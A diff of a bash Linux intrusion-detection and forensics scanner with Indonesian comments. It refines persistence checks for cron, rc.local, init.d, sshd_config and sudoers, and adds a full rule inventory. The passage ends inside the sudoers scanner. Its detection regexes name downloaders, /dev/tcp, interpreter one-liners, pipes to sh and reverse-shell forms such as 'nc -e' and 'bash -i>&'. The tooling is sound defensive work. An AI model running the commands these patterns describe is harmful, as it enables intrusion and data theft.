@@ -16,7 +16,8 @@
 #    - Pemeriksaan persistence DFIR: crontab, authorized_keys, systemd,
 #      rc.local/init.d, ld.so.preload, sudoers, /tmp & /dev/shm, uid-0.
 #    - Output: TXT, JSON, CSV, HTML (semua dibuat sekaligus).
-#    - "--list-rules" menampilkan seluruh grep keyword yang dipakai.
+#    - "--list-rules" menampilkan SEMUA aturan (signature + persistence +
+#      heuristik + korelasi) dgn ID/kategori/severity/kondisi/penjelasan.
 #    - "--selftest" membuat fixture uji (non-fungsional) lalu memverifikasi
 #      mesin deteksi & penulisan laporan.
 #
@@ -31,7 +32,19 @@
 # ============================================================================
 set -o pipefail
 
-VERSION="1.0.0"
+VERSION="1.0.1"
+
+# Changelog v1.0.1 (audit Cloud Shell):
+#   - persistence: komentar dibedakan dari instruksi aktif (cron/sudoers/rc/init.d);
+#     URL dalam komentar tidak lagi menghasilkan HIGH (FP man-db).
+#   - sudoers: NOPASSWD dilaporkan sebagai "perlu ditinjau" dgn konteks (default
+#     distro LOW / lainnya MEDIUM), + pemeriksaan permission (mode 0440, owner
+#     root) dan validasi syntax via visudo bila tersedia (sistem live saja).
+#   - ssh: dibedakan konfigurasi tertulis vs efektif (sshd first-match + Include),
+#     dan keberadaan config vs daemon berjalan/listening + batasan didokumentasi.
+#   - --list-rules: menampilkan SEMUA aturan (signature + persistence + heuristik
+#     + korelasi) dgn ID/kategori/severity/kondisi/penjelasan; konsistensi daftar
+#     diverifikasi --selftest terhadap kode.
 
 if [[ -z "${BASH_VERSION:-}" ]] || (( BASH_VERSINFO[0] < 4 )); then
   echo "ERROR: butuh bash >= 4. Jalankan ulang dengan: bash $0" >&2
@@ -68,6 +81,9 @@ declare -A HITCAP=()    # cap 3 temuan per rule per file
 declare -A SEV_COUNT=()
 
 RULE_SEV=(); RULE_CAT=(); RULE_ID=(); RULE_RE=(); RULE_NOTE=()
+# Registry check NON-signature (persistence/heuristik/korelasi/sistem) —
+# diisi load_nonsig_rules; dipakai --list-rules & verifikasi konsistensi selftest.
+NS_CAT=(); NS_SEV=(); NS_ID=(); NS_COND=(); NS_NOTE=()
 
 OUT_TXT=""; OUT_JSON=""; OUT_CSV=""; OUT_HTML=""
 WORKDIR=""; ERRLOG=""; FILES_LIST=""; SUSALL=""; ALLLIST=""
@@ -167,7 +183,7 @@ intrusift.sh v${VERSION} — Linux Threat Detection & Digital Forensics Scanner
 PAKAI:
   ./intrusift.sh -d /var/www [opsi]
   ./intrusift.sh -d /var/www -d /srv/www  (banyak webroot)
-  ./intrusift.sh --list-rules     (tampilkan semua grep keyword)
+  ./intrusift.sh --list-rules     (tampilkan SEMUA aturan)
   ./intrusift.sh --selftest       (uji mesin deteksi dgn fixture inert)
   ./intrusift.sh --version        (tampilkan versi)
 
@@ -184,8 +200,10 @@ OPS:
       --no-process      tanpa cek proses live
       --recent-days N   file web dimodifikasi N hari terakhir dilaporkan (default 7)
       --max-size MB     lewati file > MB (default 64)
-      --list-rules      tampilkan semua aturan grep (keyword, severity, arti)
-      --selftest        uji diri: fixture inert + verifikasi deteksi & laporan
+      --list-rules      tampilkan SEMUA aturan (signature + persistence + heuristik)
+                        dgn ID, kategori, severity, kondisi deteksi, penjelasan
+      --selftest        uji diri: fixture inert + verifikasi deteksi, laporan,
+                        dan konsistensi inventaris aturan
   -q                    senyap (hanya laporan)
       --no-color        tanpa warna
       --version         tampilkan versi
@@ -199,17 +217,91 @@ EXIT CODE: 0 = bersih/tanpa CRITICAL-HIGH; 1 = ada temuan CRITICAL/HIGH; 2 = sal
 EOF
 }
 
+load_nonsig_rules() {
+  (( ${#NS_ID[@]} > 0 )) && return 0
+  local cat sev id cond note
+  # --- NSRULES-BEGIN (blok data; dikecualikan saat selftest memverifikasi kode)
+  while IFS='~' read -r cat sev id cond note; do
+    [[ -z "$id" ]] && continue
+    NS_CAT+=("$cat"); NS_SEV+=("$sev"); NS_ID+=("$id"); NS_COND+=("$cond"); NS_NOTE+=("$note")
+  done <<'NSRULES'
+heuristik~HIGH~DOUBLE_EXT~nama file double-extension terbalik (*.php.jpg)~Skrip PHP menyamar sebagai media/dokumen — cek konten.
+heuristik~HIGH~IMG_SCRIPT~nama media diikuti ekstensi skrip (*.jpg.php/.jsp/.asp)~Pola upload bypass.
+heuristik~HIGH~HIDDEN_SCRIPT~dotfile skrip (.x.php/.x.sh)~Backdoor sering disembunyikan sebagai dotfile.
+heuristik~MEDIUM~HASH_NAME~nama heksadesimal >=16 char + .php~Nama khas file drop malware.
+heuristik~MEDIUM~LONG_NAME~nama acak panjang >=28 char + .php~Perlu triase manual.
+heuristik~HIGH~UPLOAD_DIR_SCRIPT~skrip di uploads/media/images/tmp/...~Tidak seharusnya ada skrip di direktori upload.
+heuristik~MEDIUM~BACKUP_SCRIPT~skrip dgn ekstensi backup (.bak/.old/.orig/...)~Backup skrip terekspos = bocor source code.
+heuristik~INFO~DOTFILE~dotfile lain di webroot (kecuali whitelist)~Listing utk triase cepat.
+htaccess~HIGH~HTACCESS_TAMPER~.htaccess/.user.ini memuat auto_prepend/append_file, AddType/AddHandler php, php_flag engine off~Persistence PHP klasik via konfigurasi webserver.
+heuristik~MEDIUM~ENV_FILE~file .env di webroot~Kredensial terekspos; pastikan ditolak webserver.
+heuristik~MEDIUM~GIT_EXPOSED~direktori .git di webroot~Seluruh source bisa diunduh.
+heuristik~HIGH~PHP_IN_IMAGE~file gambar/PDF berisi <?php~Poliglot upload (gambar yang bisa dieksekusi).
+heuristik~HIGH~POLYGLOT_HEADER~file .php diawali magic byte GIF89a/GIF87a~Skrip PHP menyamar sebagai gambar.
+heuristik~INFO~RECENT_FILES~skrip web diubah <= N hari terakhir (default 7)~Triase: apakah sesuai jadwal deployment.
+php~CRITICAL~MULTILINE_EXEC_INPUT~eval/assert/system/exec dst + input HTTP dipisah baris (file di-flat-kan)~Evasi inspeksi satu baris — RCE.
+php~CRITICAL~MULTILINE_DECODE_EXEC~rantai decode -> eksekusi dipisah baris~Payload tersembunyi lintas baris.
+php~CRITICAL~BACKTICK_INPUT~backtick shell_exec dgn input HTTP di file PHP~RCE (setara shell_exec).
+php~MEDIUM~BACKTICK_VAR~backtick dgn variabel di file PHP~Triase: shell exec via backtick.
+korrelasi~HIGH~CORR_FULL~exec + input + decode dalam satu file~Kombinasi layak triase serius (bisa pustaka sah).
+korrelasi~HIGH~CORR_EXEC_DECODE~exec + decode dalam satu file~Payload terenkode berpotensi dijalankan.
+korrelasi~HIGH~CORR_EXEC_INPUT~exec + token input HTTP dalam satu file~Korelasi lintas baris perlu ditinjau.
+korrelasi~MEDIUM~CORR_WRITE_DECODE~penulisan file + decode dalam satu file~Dropper mungkin; umum di admin CMS.
+korrelasi~MEDIUM~CORR_WRITE_INPUT~penulisan file + token input dalam satu file~Umum di form admin CMS.
+persistence~HIGH~CRON_SUSPICIOUS~indikator kuat (curl/wget/ncat//dev/tcp/base64/python -c/perl -e/php -r//tmp//dev/shm/pipe-ke-sh) pada BARIS AKTIF cron (crontab, cron.d, spool, cron.hourly/daily/weekly/monthly)~Komentar TIDAK dinilai (FP man-db diperbaiki v1.0.1); verifikasi apakah pekerjaan admin sah.
+persistence~MEDIUM~CRON_URL~URL telanjang pada baris AKTIF cron tanpa downloader umum~Perlu tinjauan; URL di dalam komentar tidak dilaporkan.
+persistence~MEDIUM~CRON_REBOOT~entri @reboot aktif di cron~Verifikasi pemilik dan perintahnya.
+persistence~MEDIUM~SSH_FORCED_CMD~authorized_keys memuat command=/no-pty/permitopen/environment=~Bisa sah (git/rsync); verifikasi pemilik.
+persistence~INFO~SSH_KEY_FILE~keberadaan file authorized_keys (+mtime)~mtime aneh = dicurigai.
+persistence~LOW~SSHD_ROOT_LOGIN~PermitRootLogin AKTIF (bukan komentar) di sshd_config/sshd_config.d~prohibit-password/without-password=LOW; yes=MEDIUM; kemunculan setelah pertama ditandai tidak-efektif (sshd first-match).
+persistence~INFO~SSHD_ROOT_EFFECTIVE~ringkasan nilai EFEKTIF PermitRootLogin (kemunculan pertama + Include inline)~Tanpa entri aktif = default OpenSSH prohibit-password; parser first-match sederhana (Match tidak dievaluasi penuh).
+persistence~INFO~SSHD_DAEMON~status sshd berjalan (pgrep) & listening (ss/netstat port 22+Port directive)~Keberadaan config ≠ daemon berjalan; hanya sistem live — sysroot non-live = batasan terdokumentasi.
+persistence~MEDIUM~SSHD_EMPTY_PASSWORDS~PermitEmptyPasswords yes aktif~Nyaris selalu salah konfigurasi.
+persistence~HIGH~SYSTEMD_SUSPICIOUS~baris Exec*/Environment/OnCalendar unit systemd memuat indikator kuat~Komentar unit otomatis terkecuali (hanya baris tsb yang dicek).
+persistence~INFO~SYSTEMD_UNIT~listing unit di /etc/systemd/system (+mtime)~Triase: unit dikenal?
+persistence~HIGH~RC_SUSPICIOUS~baris AKTIF rc.local memuat indikator kuat~Komentar diabaikan.
+persistence~HIGH~INITD_SUSPICIOUS~baris AKTIF skrip init.d memuat indikator kuat (downloader/interpreter//dev/tcp — tanpa /tmp: umum sah di init.d)~Komentar header/dokumentasi diabaikan.
+persistence~CRITICAL~LD_PRELOAD~/etc/ld.so.preload berisi entri~Indikasi kuat rootkit (library hijack).
+persistence~CRITICAL~PASSWD_UID0~UID 0 pada akun selain root di /etc/passwd~Jalur akses root tersembunyi.
+persistence~LOW~SUDOERS_NOPASSWD~NOPASSWD pada baris AKTIF sudoers (/etc/sudoers, sudoers.d)~Konteks: default distro (%sudo/%admin/%wheel/root)=LOW, lainnya=MEDIUM, untuk ALL=HIGH. Komentar dan #uid dibedakan. Konfigurasi perlu ditinjau, bukan otomatis malware.
+persistence~LOW~SUDOERS_PERMS~permission sudoers: mode != 0440 -> LOW; writable non-root / owner bukan root -> HIGH~visudo: 'bad permissions, should be mode 0440'.
+persistence~MEDIUM~SUDOERS_SYNTAX~syntax/parse error via visudo -c (hanya sistem live dgn visudo); bila dilewati -> INFO batasan~Konfigurasi bisa gagal dimuat/terindikasi diubah.
+persistence~HIGH~TMP_EXEC~file executable/skrip di /tmp,/var/tmp,/dev/shm~Lokasi favorit malware.
+persistence~CRITICAL~PROC_REVSHELL~pola reverse shell/tunnel (nc -e,/dev/tcp,bash -i>&,socket) pada proses live~Verifikasi PID dan parent.
+sistem~INFO~PERM_DENIED~jumlah lokasi yang ditolak akses saat scan~Jalankan ulang sebagai root utk hasil lengkap.
+NSRULES
+  # --- NSRULES-END
+  return 0
+}
+
 list_rules() {
   load_rules
-  printf '%-9s %-9s %-22s %s\n' "SEVERITY" "BAHASA" "ID" "GREP KEYWORD / ARTI"
-  printf '%s\n' "--------------------------------------------------------------------------------"
+  load_nonsig_rules
+  printf 'INTRUSIFT v%s — INVENTARIS SEMUA ATURAN\n' "$VERSION"
+  printf '%s\n' "(signature grep + persistence + heuristik + korelasi + sistem). Konsistensi"
+  printf '%s\n' " daftar diverifikasi --selftest: setiap ID yang di-emit kode wajib ada di sini."
+  printf '%s\n'
+  printf '%s\n' "== A. SIGNATURE RULES (grep -E atas file web; kategori = bahasa/target) =="
+  printf '%s\n' "------------------------------------------------------------------------"
+  printf '%-22s %-9s %-9s %s\n' "ID" "KATEGORI" "SEVERITY" "KONDISI DETEKSI (ERE)"
+  printf '%s\n' "------------------------------------------------------------------------"
   local i
   for i in "${!RULE_ID[@]}"; do
-    printf '%-9s %-9s %-22s %s\n' "${RULE_SEV[$i]}" "${RULE_CAT[$i]}" "${RULE_ID[$i]}" "${RULE_RE[$i]}"
-    printf '%s\n' "          catatan: ${RULE_NOTE[$i]}"
+    printf '%-22s %-9s %-9s %s\n' "${RULE_ID[$i]}" "${RULE_CAT[$i]}" "${RULE_SEV[$i]}" "${RULE_RE[$i]}"
+    printf '    %s\n' "${RULE_NOTE[$i]}"
   done
-  printf '%s\n' "--------------------------------------------------------------------------------"
-  printf 'Total aturan: %d\n' "${#RULE_ID[@]}"
+  printf '%s\n' "------------------------------------------------------------------------"
+  printf '%s\n' "== B. CHECKS NON-SIGNATURE (persistence/heuristik/korelasi/sistem) =="
+  printf '%s\n' "------------------------------------------------------------------------"
+  printf '%-22s %-12s %-11s %s\n' "ID" "KATEGORI" "SEVERITY" "KONDISI DETEKSI"
+  printf '%s\n' "------------------------------------------------------------------------"
+  for i in "${!NS_ID[@]}"; do
+    printf '%-22s %-12s %-11s %s\n' "${NS_ID[$i]}" "${NS_CAT[$i]}" "${NS_SEV[$i]}" "${NS_COND[$i]}"
+    printf '    %s\n' "${NS_NOTE[$i]}"
+  done
+  printf '%s\n' "------------------------------------------------------------------------"
+  printf 'Total aturan: %d signature + %d non-signature = %d\n' \
+    "${#RULE_ID[@]}" "${#NS_ID[@]}" "$(( ${#RULE_ID[@]} + ${#NS_ID[@]} ))"
 }
 
 # ----------------------------------------------------------------------------
@@ -351,11 +443,108 @@ RULES
   return 0
 }
 
-# Keyword persistence yang dicurigai di cron/systemd/init/rc
-PK_SUSPECT='(curl|wget|ncat|/dev/tcp|base64|python[0-9]? +-c|perl +-e|php +-r|/tmp/|/dev/shm|chmod +777|https?://|bash +-c|sh +-c|\.sh +-|\| *sh)'
-PK_EXEC='(curl|wget|ncat|/dev/tcp|base64|python[0-9]? +-c|perl +-e|php +-r|/tmp/|/dev/shm|chmod +777|bash +-c|sh +-c)'
-PK_INIT='(curl|wget|ncat|/dev/tcp|base64|python[0-9]? +-c|perl +-e|php +-r|chmod +777|bash +-c|sh +-c)'
+# ----------------------------------------------------------------------------
+# Keyword persistence — diterapkan HANYA pada bagian AKTIF baris (komentar
+# dibuang lebih dulu oleh scan_persist_file/sudoers_active).
+#   PK_EXEC   : indikator KUAT -> HIGH (downloader, interpreter, /dev/tcp,
+#               /tmp//dev/shm, pipe-to-sh, decode payload). Tanpa escape
+#               backslash agar aman utk awk -v dan bash =~.
+#   PK_WEAK   : indikator LEMAK (URL telanjang) -> MEDIUM CRON_URL.
+#               URL di dalam KOMENTAR tidak dilaporkan (FP man-db diperbaiki).
+# ----------------------------------------------------------------------------
+PK_EXEC='(curl|wget|ncat|/dev/tcp|base64|python[0-9]? +[-]c|perl +[-]e|php +[-]r|/tmp/|/dev/shm|chmod +777|bash +[-]c|sh +[-]c|[.]sh +[-]|[|] *(ba|z)?sh([[:space:]]|;|&|$))'
+# PK_INIT utk skrip init.d: TANPA /tmp//dev/shm — penggunaan /tmp sangat umum
+# pada skrip init sah (mktemp, dir socket X11, dll) -> tidak boleh jadi HIGH.
+PK_INIT='(curl|wget|ncat|/dev/tcp|base64|python[0-9]? +[-]c|perl +[-]e|php +[-]r|chmod +777|bash +[-]c|sh +[-]c)'
+PK_WEAK='https?://'
 PK_HTACCESS='(auto_prepend_file|auto_append_file|AddType[[:space:]]+application/x-httpd-php|AddHandler[[:space:]]+application/x-httpd-php|php_flag[[:space:]]+engine[[:space:]]+off)'
+
+# ----------------------------------------------------------------------------
+# Helper: buang komentar utk membedakan instruksi AKTIF dari komentar
+# ----------------------------------------------------------------------------
+strip_shell_comment() {
+  # shell: '#' di awal baris atau setelah spasi/tab = komentar.
+  # '#' di tengah token (${x#..}, $#, 'literal #', ${x##..}) TIDAK dianggap komentar.
+  local s=$1 i n=${#s} c prev
+  [[ $s =~ ^[[:space:]]*# ]] && return 1
+  for ((i=1; i<n; i++)); do
+    c=${s:i:1}
+    if [[ $c == '#' ]]; then
+      prev=${s:i-1:1}
+      if [[ $prev == ' ' || $prev == $'\t' ]]; then
+        s=${s:0:i}
+        break
+      fi
+    fi
+  done
+  [[ -n ${s//[[:space:]]/} ]] || return 1
+  printf '%s' "$s"
+  return 0
+}
+
+sudoers_active() {
+  # sudoers: '#' = komentar KECUALI #uid (digit), %#gid (diawali '%', aman), dan
+  # direktif #include/#includedir (juga @include/@includedir, #%include).
+  local s=$1 i n=${#s} c prev nxt
+  if [[ $s =~ ^[[:space:]]*# ]]; then
+    [[ $s =~ ^[[:space:]]*#[0-9] || $s =~ ^[[:space:]]*#[@%]?include ]] && { printf '%s' "$s"; return 0; }
+    return 1
+  fi
+  for ((i=1; i<n; i++)); do
+    c=${s:i:1}
+    if [[ $c == '#' ]]; then
+      prev=${s:i-1:1}
+      if [[ $prev == ' ' || $prev == $'\t' ]]; then
+        nxt=${s:i+1:1}
+        [[ $nxt =~ ^[0-9] ]] && continue          # #uid — bukan komentar
+        s=${s:0:i}
+        break
+      fi
+    fi
+  done
+  [[ -n ${s//[[:space:]]/} ]] || return 1
+  printf '%s' "$s"
+  return 0
+}
+
+scan_persist_file() {
+  # scan_persist_file ID_HIGH ID_WEAK MODE PATTERN FILE...
+  #   MODE=crontab : baris komentar = diawali '#' (crontab tidak punya komentar
+  #                  inline; '#' di tengah baris adalah bagian dari command).
+  #   MODE=shell   : komentar inline dibuang via strip_shell_comment.
+  #   ID_WEAK="-"  = tanpa tingkat lemak (URL telanjang tidak dilaporkan).
+  #   PATTERN      = regex ERE indikator kuat (PK_EXEC / PK_INIT).
+  # Evaluasi dilakukan pada bagian AKTIF; snippet menampilkan baris asli.
+  local idh=$1 idw=$2 mode=$3 pat=$4; shift 4
+  local f ln s active
+  for f in "$@"; do
+    [[ -f $f && -r $f ]] || continue
+    ln=0
+    while IFS= read -r s || [[ -n $s ]]; do
+      (( ln++ ))
+      if [[ $mode == crontab ]]; then
+        [[ $s =~ ^[[:space:]]*# ]] && continue
+        active=$s
+      else
+        active=$(strip_shell_comment "$s") || continue
+      fi
+      if [[ $active =~ $pat ]]; then
+        case $idh in
+          CRON_SUSPICIOUS)   add_finding HIGH persistence "$f" "$ln" "$idh" "$s" \
+            "Indikator kuat (curl/wget/ncat//dev/tcp/base64/python -c/perl -e/php -r//tmp//dev/shm/pipe-ke-sh) pada baris AKTIF cron — verifikasi apakah pekerjaan admin yang sah." ;;
+          RC_SUSPICIOUS)     add_finding HIGH persistence "$f" "$ln" "$idh" "$s" \
+            "Indikator kuat pada baris aktif rc.local — verifikasi apakah pekerjaan admin yang sah." ;;
+          INITD_SUSPICIOUS)  add_finding HIGH persistence "$f" "$ln" "$idh" "$s" \
+            "Indikator kuat pada baris aktif skrip init.d — verifikasi apakah pekerjaan admin yang sah." ;;
+        esac
+      elif [[ $idw != "-" && $active =~ $PK_WEAK ]]; then
+        add_finding MEDIUM persistence "$f" "$ln" "$idw" "$s" \
+          "URL pada baris perintah AKTIF tanpa downloader umum (curl/wget/nc) — konfigurasi perlu ditinjau, bukan otomatis malware. URL di dalam komentar TIDAK dilaporkan."
+      fi
+    done < "$f"
+  done
+  return 0
+}
 
 # ----------------------------------------------------------------------------
 # Heuristik nama file (rel = path relatif dari webroot, tanpa ./
@@ -682,39 +871,31 @@ scan_root() {
 # ----------------------------------------------------------------------------
 pfile() { local p="$1"; if [[ "$SYSROOT" == "/" ]]; then printf '%s' "$p"; else printf '%s%s' "$SYSROOT" "$p"; fi; }
 
-grep_persist() {
-  # grep_persist LABEL PATTERN FILES... — lapor HIGH jika pattern cocok
-  local label=$1 pat=$2; shift 2
-  local f h p ln snip rest
-  for f in "$@"; do
-    [[ -f "$f" ]] || continue
-    mapfile -t HITS < <(grep -H -E -i -n -a -- "$pat" -- "$f" 2>>"$ERRLOG")
-    for h in "${HITS[@]}"; do
-      p=${h%%:*}; rest=${h#*:}; ln=${rest%%:*}; snip=${rest#*:}
-      [[ $ln =~ ^[0-9]+$ ]] || { ln=0; snip=$rest; }
-      add_finding HIGH persistence "$p" "$ln" "$label" "$snip" \
-        "Keyword mencurigakan di file persistence — verifikasi apakah ini pekerjaan admin yang sah."
-    done
-  done
-  return 0
-}
-
 persist_cron() {
   hdr "Persistence: cron"
-  local cf
-  local cand=()
-  cand+=("$(pfile /etc/crontab)")
-  for cf in $(pfile /etc/cron.d)/* ; do [[ -f "$cf" ]] && cand+=("$cf"); done
-  for cf in $(pfile /var/spool/cron)/* $(pfile /var/spool/cron/crontabs)/* ; do [[ -f "$cf" ]] && cand+=("$cf"); done
-  for cf in $(pfile /etc/cron.hourly)/* $(pfile /etc/cron.daily)/* $(pfile /etc/cron.weekly)/* $(pfile /etc/cron.monthly)/* ; do [[ -f "$cf" ]] && cand+=("$cf"); done
-  grep_persist CRON_SUSPICIOUS "$PK_SUSPECT" "${cand[@]}"
-  # @reboot -> MEDIUM
+  local d cf
+  local candtab=() candsh=()
+  # format crontab (baris: jadwal + command; '#' inline adalah bagian command)
+  for d in /etc/crontab /etc/cron.d /var/spool/cron /var/spool/cron/crontabs; do
+    while IFS= read -r -d '' cf; do candtab+=("$cf"); done < <(find "$(pfile "$d")" -maxdepth 1 -type f -print0 2>>"$ERRLOG")
+  done
+  # skrip shell run-parts (komentar inline diabaikan)
+  for d in /etc/cron.hourly /etc/cron.daily /etc/cron.weekly /etc/cron.monthly; do
+    while IFS= read -r -d '' cf; do candsh+=("$cf"); done < <(find "$(pfile "$d")" -maxdepth 1 -type f -print0 2>>"$ERRLOG")
+  done
+  # HANYA baris AKTIF dinilai (komentar dibuang):
+  #   indikator kuat (curl/wget/ncat//dev/tcp/base64/interpreter//tmp//dev/shm/pipe-sh) -> HIGH
+  #   URL telanjang pada baris aktif -> MEDIUM (URL di komentar TIDAK dilaporkan)
+  scan_persist_file CRON_SUSPICIOUS CRON_URL crontab "$PK_EXEC" "${candtab[@]}"
+  scan_persist_file CRON_SUSPICIOUS CRON_URL shell "$PK_EXEC" "${candsh[@]}"
+  # @reboot -> MEDIUM (baris aktif saja)
   local f h p ln snip rest
-  for f in "${cand[@]}"; do
+  for f in "${candtab[@]}" "${candsh[@]}"; do
     [[ -f "$f" ]] || continue
     mapfile -t HITS < <(grep -H -n -E -- '@reboot' -- "$f" 2>>"$ERRLOG")
     for h in "${HITS[@]}"; do
       p=${h%%:*}; rest=${h#*:}; ln=${rest%%:*}; snip=${rest#*:}
+      [[ $snip =~ ^[[:space:]]*# ]] && continue
       add_finding MEDIUM persistence "$p" "$ln" CRON_REBOOT "$snip" \
         "Entri @reboot di cron — verifikasi pemilik dan perintahnya."
     done
@@ -739,6 +920,102 @@ persist_ssh() {
       "File authorized_keys (catat mtime; mtime aneh = dicurigai)."
   done < <(find "$(pfile /root/.ssh)" "$(pfile /home)"/*/\.ssh -maxdepth 1 -type f -name 'authorized_keys*' -print0 2>>"$ERRLOG")
   okm "Cek SSH keys selesai"
+}
+
+# Tracker nilai efektif sshd (kemunculan PERTAMA menang — sshd first-match)
+EFF_PRL=""; EFF_PRL_SRC=""; EFF_PRL_LN=0; EFF_PRL_MATCH=0; SSHD_PORTS=""; MATCHBLK=0
+
+_ssd_parse() {
+  # _ssd_parse FILE DEPTH — parse sshd_config.
+  # sshd: "Empty lines and lines starting with '#' are comments" (tanpa komentar
+  # inline). Include diproses inline sesuai posisi (semantik sshd). Batasan:
+  # blok Match hanya ditandai (kondisional), tidak dievaluasi per-koneksi.
+  local f=$1 depth=$2 dir ln s kw rest val g gp
+  [[ -f "$f" && $depth -le 2 ]] || return 0
+  dir=${f%/*}
+  ln=0
+  while IFS= read -r s || [[ -n $s ]]; do
+    (( ln++ ))
+    [[ $s =~ ^[[:space:]]*$ || $s =~ ^[[:space:]]*# ]] && continue
+    kw=${s%%[[:space:]]*}; rest=${s#"$kw"}; kw=${kw,,}
+    case $kw in
+      include)
+        for g in $rest; do
+          [[ $g != /* ]] && g="$dir/$g"
+          [[ $SYSROOT != "/" && $g == /* ]] && g="${SYSROOT%/}$g"   # path absolut milik sysroot
+          for gp in $g; do                   # expand glob pola include
+            [[ -f $gp ]] && _ssd_parse "$gp" $((depth+1))
+          done
+        done ;;
+      permitrootlogin)
+        val=$rest; val=${val#"${val%%[![:space:]]*}"}; val=${val%%[[:space:]]*}; val=${val,,}
+        local sev=LOW note
+        [[ $val == yes ]] && sev=MEDIUM
+        if [[ -n $EFF_PRL ]]; then
+          note="PermitRootLogin tertulis tapi TIDAK EFEKTIF — nilai sudah ditentukan di $EFF_PRL_SRC:$EFF_PRL_LN (sshd first-match)."
+        else
+          EFF_PRL=$val; EFF_PRL_SRC=$f; EFF_PRL_LN=$ln; EFF_PRL_MATCH=$MATCHBLK
+          note="PermitRootLogin tertulis — kemunculan pertama, sehingga ini nilai EFEKTIF (sshd first-match)."
+        fi
+        add_finding "$sev" persistence "$f" "$ln" SSHD_ROOT_LOGIN "$s" "$note" ;;
+      permitemptypasswords)
+        val=$rest; val=${val#"${val%%[![:space:]]*}"}; val=${val%%[[:space:]]*}; val=${val,,}
+        [[ $val == yes ]] && add_finding MEDIUM persistence "$f" "$ln" SSHD_EMPTY_PASSWORDS "$s" \
+          "PermitEmptyPasswords yes — akun tanpa password boleh login; nyaris selalu salah konfigurasi." ;;
+      match)
+        MATCHBLK=1 ;;   # direktif setelah Match bersifat kondisional s.d. Match berikutnya/EOF
+      port)
+        [[ $rest =~ [0-9]+ ]] && SSHD_PORTS+="${BASH_REMATCH[0]} " ;;
+    esac
+  done < "$f"
+  return 0
+}
+
+_ssd_daemon_status() {
+  # Keberadaan sshd_config ≠ daemon berjalan/listening. Proses/listen hanya
+  # diperiksa pada sistem live (SYSROOT=/) — batasan didokumentasikan.
+  if [[ "$SYSROOT" != "/" ]]; then
+    add_finding INFO persistence "$(pfile /etc/ssh/sshd_config)" 0 SSHD_DAEMON "sysroot non-live" \
+      "Batasan: status proses/listen sshd TIDAK diperiksa (SYSROOT=$SYSROOT bukan sistem live); hanya analisis config tertulis."
+    return 0
+  fi
+  local running="tidak" listening="tidak" lports="" p out
+  if command -v pgrep >/dev/null 2>&1 && pgrep -x sshd >/dev/null 2>&1; then running="ya"; fi
+  if command -v ss >/dev/null 2>&1 || command -v netstat >/dev/null 2>&1; then
+    out=$(ss -tln 2>/dev/null || netstat -tln 2>/dev/null || true)
+    for p in 22 ${SSHD_PORTS:-}; do
+      if printf '%s\n' "$out" | grep -qE "(^|[[:space:]])[0-9.:]+:$p([[:space:]]|$)"; then
+        listening="ya"; lports+=" $p"
+      fi
+    done
+  else
+    lports=" (ss/netstat tidak tersedia)"
+  fi
+  add_finding INFO persistence "process" 0 SSHD_DAEMON "daemon=$running listening=$listening${lports:+ ports=$lports}" \
+    "Status SSH daemon: config tertulis TIDAK berarti sshd berjalan/listening (dan sebaliknya, config bisa di-override run-time)."
+}
+
+persist_sshd() {
+  hdr "Persistence: sshd_config (tertulis vs efektif)"
+  local mainf; mainf="$(pfile /etc/ssh/sshd_config)"
+  if [[ ! -f "$mainf" && ! -d "$(pfile /etc/ssh/sshd_config.d)" ]]; then
+    log "  (tidak ada sshd_config — dilewati)"
+    return 0
+  fi
+  EFF_PRL=""; EFF_PRL_SRC=""; EFF_PRL_LN=0; EFF_PRL_MATCH=0; SSHD_PORTS=""; MATCHBLK=0
+  _ssd_parse "$mainf" 0
+  local effnote="Nilai EFEKTIF PermitRootLogin = ${EFF_PRL:-<default OpenSSH: prohibit-password>} (kemunculan pertama — sshd first-match)."
+  [[ -n $EFF_PRL && $EFF_PRL_MATCH -eq 1 ]] && effnote+=" Entri berada dalam blok Match (kondisional)."
+  effnote+=" Batasan: parser first-match sederhana; Include dimodelkan inline; direktif per-koneksi tidak dievaluasi."
+  if [[ -n $EFF_PRL ]]; then
+    add_finding INFO persistence "$EFF_PRL_SRC" "$EFF_PRL_LN" SSHD_ROOT_EFFECTIVE \
+      "PermitRootLogin efektif: $EFF_PRL" "$effnote"
+  else
+    add_finding INFO persistence "$mainf" 0 SSHD_ROOT_EFFECTIVE \
+      "tidak ada PermitRootLogin aktif" "$effnote"
+  fi
+  _ssd_daemon_status
+  okm "Cek sshd_config selesai"
 }
 
 persist_systemd() {
@@ -768,12 +1045,99 @@ persist_systemd() {
         "Baris Exec unit systemd memuat keyword mencurigakan — verifikasi."
     done
   done < <(find "$(pfile /usr/lib/systemd/system)" -maxdepth 1 -name '*.service' -type f -size -2M -print0 2>>"$ERRLOG")
-  # rc.local & init.d
-  grep_persist RC_SUSPICIOUS "$PK_SUSPECT" "$(pfile /etc/rc.local)" "$(pfile /etc/rc.d/rc.local)"
+  # rc.local & init.d — hanya baris AKTIF (komentar diabaikan); init.d memakai
+  # PK_INIT (tanpa /tmp//dev/shm) agar skrip init sah tidak jadi HIGH
+  scan_persist_file RC_SUSPICIOUS - shell "$PK_EXEC" "$(pfile /etc/rc.local)" "$(pfile /etc/rc.d/rc.local)"
   while IFS= read -r -d '' f; do
-    grep_persist INITD_SUSPICIOUS "$PK_INIT" "$f"
+    scan_persist_file INITD_SUSPICIOUS - shell "$PK_INIT" "$f"
   done < <(find "$(pfile /etc/init.d)" -maxdepth 1 -type f -print0 2>>"$ERRLOG")
   okm "Cek systemd/rc selesai"
+}
+
+_sudoers_scan_file() {
+  # NOPASSWD pada baris AKTIF saja + konteks + permission file (mode 0440, root).
+  local f=$1 ln s active tok note sev
+  [[ -f $f && -r $f ]] || return 0
+  ln=0
+  while IFS= read -r s || [[ -n $s ]]; do
+    (( ln++ ))
+    active=$(sudoers_active "$s") || continue
+    [[ ${active,,} == *nopasswd* ]] || continue
+    tok=${active%%[[:space:]]*}
+    sev=MEDIUM
+    note="sudo NOPASSWD — konfigurasi yang PERLU DITINJAU, bukan otomatis malware. Verifikasi pemilik entri, host, dan command yang diizinkan."
+    case $tok in
+      '%sudo'|'%admin'|'%wheel'|'root')
+        sev=LOW
+        note="sudo NOPASSWD untuk '$tok' — pola bawaan umum distro (Debian/Ubuntu: %sudo). Tetap tinjau kebijakan; bukan indikasi malware." ;;
+      'ALL')
+        sev=HIGH
+        note="sudo NOPASSWD untuk SEMUA pengguna (ALL) — nyaris selalu tidak sah; tinjau SEGERA." ;;
+    esac
+    add_finding "$sev" persistence "$f" "$ln" SUDOERS_NOPASSWD "$s" "$note"
+  done < "$f"
+  # permission: sudoers wajib mode 0440 milik root (visudo: 'bad permissions')
+  local mode owner w
